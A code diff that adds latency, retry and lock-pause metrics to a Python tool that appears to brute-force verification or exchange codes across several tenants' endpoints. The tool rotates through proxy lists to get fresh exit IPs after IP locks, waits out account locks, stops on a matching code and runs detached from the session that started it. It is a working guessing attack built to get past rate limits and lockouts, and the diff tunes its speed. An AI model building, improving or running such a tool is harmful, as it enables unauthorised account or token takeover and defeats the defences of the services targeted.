@@ -23,8 +23,13 @@ Features:
   - Checkpoint/resume: (target, code) pairs with a final verdict are skipped
   - One console line per request; full header/body dump once per response shape
   - Live progress with counts, rate, ETA; metrics every 10 finals or 30 s
+  - Speed metrics: latency avg/p95, worker-time split (request vs tenant-lock
+    vs pool vs pacing), in-flight worker gauge, retries, per-tenant lock pauses
 
 Usage:
+  .venv/bin/python sweep_launcher.py --proxy-file proxies_dataimpulse.txt --no-stage-2
+                                     # detached run: survives the session that
+                                     # started it ending (SSH/Rex disconnect)
   .venv/bin/python probe_runner.py --proxy-file proxies_free.txt   # normal run
   .venv/bin/python probe_runner.py --fresh                         # ignore checkpoint
   .venv/bin/python probe_runner.py --stop-on-match                 # halt on first MATCH
@@ -37,7 +42,7 @@ import re
 import sys
 import threading
 import time
-from collections import Counter
+from collections import Counter, deque
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import datetime
 from urllib.parse import urlparse
@@ -106,6 +111,36 @@ FINAL_COUNT = 0                     # codes with a final verdict this run
 LAST_METRICS = 0.0                  # monotonic; 30s metrics beat
 START_MONO = time.monotonic()       # run start
 _local = threading.local()          # per-thread requests.Session
+
+# Speed metrics: where worker time goes and how fast requests answer.
+LATENCIES = deque(maxlen=1000)      # recent stage-1 latencies (ms) for avg/p95
+T_REQ = 0.0                         # cumulative worker-seconds inside requests
+T_LOCK = 0.0                        # cumulative worker-seconds waiting on tenant locks
+T_SLOT = 0.0                        # cumulative worker-seconds waiting on pacing slots
+T_POOL = 0.0                        # cumulative worker-seconds waiting on the proxy pool
+INFLIGHT = 0                        # workers currently inside a stage-1 request
+INFLIGHT_MAX = 0                    # high-water mark of INFLIGHT
+WORKER_COUNT = 0                    # configured worker count (for the gauge)
+LOCK_SECS = {}                      # tenant key -> cumulative pause seconds
+LOCK_N = Counter()                  # tenant key -> server lock events seen
+RETRY_COUNT = 0                     # non-final retries (network errors, rate limits)
+PREV_METRIC = (0.0, 0)              # (monotonic, count) at the previous metrics beat
+
+
+def note_wait(field, secs):
+    """Record worker-seconds spent not-in-request: field is req/lock/slot/pool."""
+    global T_REQ, T_LOCK, T_SLOT, T_POOL
+    if secs <= 0:
+        return
+    with GUARD:
+        if field == "req":
+            T_REQ += secs
+        elif field == "lock":
+            T_LOCK += secs
+        elif field == "slot":
+            T_SLOT += secs
+        elif field == "pool":
+            T_POOL += secs
 
 
 def now_str():
@@ -245,12 +280,18 @@ def dump_shape_once(stage, status, body, headers, code, outcome, verbose):
 def wait_if_locked(tenant):
     """Sleep until this tenant's lock deadline (account lock or direct-run
     backoff) is over. Other tenants are unaffected."""
+    started = time.monotonic()
     while not STOP.is_set():
         with GUARD:
             remaining = TENANT_LOCK_UNTIL.get(tenant, 0.0) - time.monotonic()
         if remaining <= 0:
-            return
+            break
         time.sleep(min(remaining, 1.0))
+    slept = time.monotonic() - started
+    if slept > 0:
+        note_wait("lock", slept)
+        with GUARD:
+            LOCK_SECS[tenant] = LOCK_SECS.get(tenant, 0.0) + slept
 
 
 def wait_for_slot(interval):
@@ -259,12 +300,14 @@ def wait_for_slot(interval):
     global NEXT_SLOT
     if interval <= 0:
         return
+    started = time.monotonic()
     with GUARD:
         slot = max(time.monotonic(), NEXT_SLOT)
         NEXT_SLOT = slot + interval
     delay = slot - time.monotonic()
     if delay > 0:
         time.sleep(delay)
+    note_wait("slot", time.monotonic() - started)
 
 
 # Rotating gateways: one URL, new exit IP per TCP connection. They need
@@ -323,6 +366,7 @@ def wait_for_pool(tenant):
     expires. Returns immediately when the pool is empty or unrestricted."""
     if not PROXY_LIST:
         return
+    started = time.monotonic()
     while not STOP.is_set():
         with GUARD:
             now = time.monotonic()
@@ -330,9 +374,10 @@ def wait_for_pool(tenant):
                          if t == tenant and d > now]
             deadlines += [d for d in PROXY_COOL_DOWN.values() if d > now]
             if not deadlines:
-                return
+                break
             remaining = min(deadlines) - now
         time.sleep(min(remaining, 5.0))
+    note_wait("pool", time.monotonic() - started)
 
 
 def handle_proxy_failure(proxy):
@@ -374,17 +419,32 @@ def ban_exit_ip(proxy, tenant, seconds=LOCK_24H):
 def exchange_code(target, code, proxy, args):
     """Stage 1: validate one code. Returns (verdict, token) where verdict is
     'match' / 'denied' / 'locked' / 'rate' / 'unexpected' / 'error'."""
+    global INFLIGHT, INFLIGHT_MAX
     payload = build_exchange_payload(target, code)
     req_proxies = {"http": proxy, "https": proxy} if proxy else None
     req_headers = {"Connection": "close"} if is_gateway(proxy) else None
     started = time.monotonic()
+    with GUARD:
+        INFLIGHT += 1
+        INFLIGHT_MAX = max(INFLIGHT_MAX, INFLIGHT)
     try:
         response = get_session().post(EXCHANGE_URL, data=payload,
                                       proxies=req_proxies, headers=req_headers,
                                       timeout=args.timeout)
     except requests.RequestException as exc:
-        return "error", None, str(exc), 0
+        latency_ms = int((time.monotonic() - started) * 1000)
+        # Timeouts count too: when errors spike, latency p95 must show it.
+        note_wait("req", latency_ms / 1000.0)
+        with GUARD:
+            LATENCIES.append(latency_ms)
+        return "error", None, str(exc), latency_ms
+    finally:
+        with GUARD:
+            INFLIGHT -= 1
     latency_ms = int((time.monotonic() - started) * 1000)
+    note_wait("req", latency_ms / 1000.0)
+    with GUARD:
+        LATENCIES.append(latency_ms)
     body_text = response.text or ""
     status = response.status_code
 
@@ -474,6 +534,8 @@ def validate_code(target, code, args):
         if verdict == "error":
             handle_proxy_failure(proxy)
             net_retries += 1
+            with GUARD:
+                RETRY_COUNT += 1
             log_attempt({
                 "ts": now_str(), "stage": "exchange", "target": target["name"],
                 "code": code, "proxy": proxy, "outcome": "ERROR", "error": message,
@@ -492,6 +554,8 @@ def validate_code(target, code, args):
 
         if verdict == "locked":
             kind, secs = message  # lock_kind() + lock_seconds() results
+            with GUARD:
+                LOCK_N[target["tenant"]] += 1
             if kind == "ip":
                 if is_gateway(proxy):
                     pass  # rotation hands out a fresh exit IP on the retry
@@ -521,6 +585,8 @@ def validate_code(target, code, args):
         if verdict == "rate":
             handle_proxy_success(proxy)
             net_retries += 1
+            with GUARD:
+                RETRY_COUNT += 1
             if net_retries > MAX_RETRIES:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
                         "message": "rate limited, retries exhausted"}
@@ -530,6 +596,8 @@ def validate_code(target, code, args):
         if verdict == "unexpected":
             handle_proxy_success(proxy)
             net_retries += 1
+            with GUARD:
+                RETRY_COUNT += 1
             if net_retries > MAX_RETRIES:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
                         "message": f"unexpected: {message}"}
@@ -585,7 +653,7 @@ def load_checkpoint():
 
 
 def maybe_metrics(count, total, tasks_left):
-    global LAST_METRICS
+    global LAST_METRICS, PREV_METRIC
     now = time.monotonic()
     with GUARD:
         due = (count % 10 == 0 and count > 0) or (now - LAST_METRICS >= 30 and count > 0)
@@ -595,16 +663,44 @@ def maybe_metrics(count, total, tasks_left):
         return
     elapsed = now - START_MONO
     rate = count / elapsed * 60 if elapsed > 0 else 0
-    eta_min = (tasks_left / rate) if rate > 0 else float("inf")
     with GUARD:
         stats = dict(STATS)
         proxies_left = len(PROXY_LIST)
-    print(f"--- Progress: {count}/{total} | {stats} | {rate:.1f} codes/min | "
-          f"ETA {eta_min:.1f} min | proxies: {proxies_left} ---")
+        lat = sorted(LATENCIES)
+        inflight = INFLIGHT
+        worker_count = WORKER_COUNT
+        t_req, t_lock, t_slot, t_pool = T_REQ, T_LOCK, T_SLOT, T_POOL
+        retries = RETRY_COUNT
+        lock_secs = dict(LOCK_SECS)
+        prev_t, prev_c = PREV_METRIC
+        PREV_METRIC = (now, count)
+    # Windowed rate since the previous beat: the cumulative average hides a
+    # slow-down (or speed-up) that just happened; the window rate is what the
+    # ETA should use.
+    win = (count - prev_c) / (now - prev_t) * 60 if now > prev_t else 0.0
+    eta_rate = win if win > 0 else rate
+    eta_min = (tasks_left / eta_rate) if eta_rate > 0 else float("inf")
+    lat_txt = "-"
+    if lat:
+        avg = sum(lat) / len(lat)
+        p95 = lat[min(len(lat) - 1, int(len(lat) * 0.95))]
+        lat_txt = f"{avg:.0f}/{p95}ms"
+    accounted = t_req + t_lock + t_slot + t_pool
+    split = "-"
+    if accounted > 0:
+        split = (f"req {t_req / accounted:.0%} lock {t_lock / accounted:.0%} "
+                 f"pool {t_pool / accounted:.0%} slot {t_slot / accounted:.0%}")
+    top = sorted(lock_secs.items(), key=lambda kv: -kv[1])[:2]
+    lock_txt = ", ".join(f"{k} {v:.0f}s" for k, v in top if v >= 5) or "-"
+    print(f"--- Progress: {count}/{total} | {stats} | {rate:.1f} c/min avg, "
+          f"{win:.1f} c/min win | ETA {eta_min:.0f} min | lat {lat_txt} avg/p95 | "
+          f"inflight {inflight}/{worker_count} | worker time: {split} | "
+          f"retries {retries} | lock pauses: {lock_txt} | "
+          f"proxies: {proxies_left} ---")
 
 
 def run_probe_sweep(targets, codes, args):
-    global FINAL_COUNT, START_MONO, LAST_METRICS
+    global FINAL_COUNT, START_MONO, LAST_METRICS, WORKER_COUNT
 
     done, matches = (set(), {})
     if not args.fresh:
@@ -634,6 +730,7 @@ def run_probe_sweep(targets, codes, args):
           f"stage 2: {'off' if args.no_stage_2 else 'on'}")
     START_MONO = time.monotonic()
     LAST_METRICS = time.monotonic()
+    WORKER_COUNT = args.workers
 
     with ThreadPoolExecutor(max_workers=args.workers) as executor:
         future_to_task = {executor.submit(validate_code, t, c, args): (t, c)
@@ -671,12 +768,29 @@ def run_probe_sweep(targets, codes, args):
     elapsed = time.monotonic() - START_MONO
     print(f"\nDone in {elapsed:.1f}s. Final stats: {dict(STATS)}")
     with GUARD:
+        lat = sorted(LATENCIES)
         summary = {
             "finished_at": datetime.now().isoformat(timespec="seconds"),
             "elapsed_seconds": round(elapsed, 1),
             "stats": dict(STATS),
             "attempts_logged": ATTEMPT_COUNT,
             "matches": dict(MATCHES),
+            "speed": {
+                "worker_seconds": {
+                    "request": round(T_REQ, 1),
+                    "tenant_lock_wait": round(T_LOCK, 1),
+                    "pool_wait": round(T_POOL, 1),
+                    "pacing_wait": round(T_SLOT, 1),
+                },
+                "latency_ms": {
+                    "avg": round(sum(lat) / len(lat)) if lat else None,
+                    "p95": lat[min(len(lat) - 1, int(len(lat) * 0.95))] if lat else None,
+                    "samples": len(lat),
+                },
+                "retries": RETRY_COUNT,
+                "lock_events": dict(LOCK_N),
+                "lock_pause_seconds": {k: round(v, 1) for k, v in LOCK_SECS.items()},
+            },
         }
     with open(FINAL_RESULTS, "w", encoding="utf-8") as fh:
         json.dump(summary, fh, indent=2)
